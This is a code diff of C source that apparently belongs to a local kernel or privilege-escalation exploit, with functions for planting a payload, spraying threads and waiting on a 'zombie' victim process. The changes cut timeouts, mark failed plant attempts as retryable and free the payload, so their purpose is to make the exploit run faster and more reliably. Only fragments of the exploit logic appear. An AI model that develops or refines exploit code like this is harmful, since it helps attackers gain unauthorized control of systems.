@@ -1039,8 +1039,10 @@ static void run_target(void)
 
 static int wait_zombie(pid_t pid, siginfo_t *si)
 {
+    /* 0.2ms x 25000 = bounded 5s wait (was 20s). Healthy zombie
+     * arrival is sub-second; a longer wait only hides a stuck victim. */
     struct timespec pause = {.tv_nsec = 200000};
-    for (int i = 0; i < 100000; i++)
+    for (int i = 0; i < 25000; i++)
     {
         memset(si, 0, sizeof(*si));
         if (waitid(P_PID, (id_t)pid, si, WEXITED | WNOHANG | WNOWAIT))
@@ -1675,8 +1677,10 @@ static void run_plant(unsigned long long target, int tag, int mode,
         for (int i = 0; i < SPRAY_THREADS; i++)
             pthread_join(th[i], NULL);
         trace_stop();
-        logf("[-] plant%d no zombie; holding child\n", tag);
+        logf("[-] plant%d no zombie; holding child (retryable)\n", tag);
         g_held++;
+        res->retry = 1;
+        free(payload);
         return;
     }
     logf("[+] plant%d target=%d etid=%d zombie code=%d status=%d\n",
@@ -1699,8 +1703,10 @@ static void run_plant(unsigned long long target, int tag, int mode,
             free(payload);
             return;
         }
-        logf("[-] plant%d reap status not SIGKILL; holding zombie\n", tag);
+        logf("[-] plant%d reap status not SIGKILL; holding zombie (retryable)\n", tag);
         g_held++;
+        res->retry = 1;
+        free(payload);
         return;
     }
     atomic_store(&g_burst, 1);
@@ -1708,7 +1714,9 @@ static void run_plant(unsigned long long target, int tag, int mode,
     long t1 = now_ms();
     int hit = 0;
 
-    while (!hit && now_ms() - t1 < 15000)
+    /* Healthy bursts hit in 40-450ms. 4s is generous headroom and
+     * keeps a missed burst from stalling the run for 15s/attempt. */
+    while (!hit && now_ms() - t1 < 4000)
     {
         for (int cpu = 0; cpu < 8 && !hit; cpu++)
         {
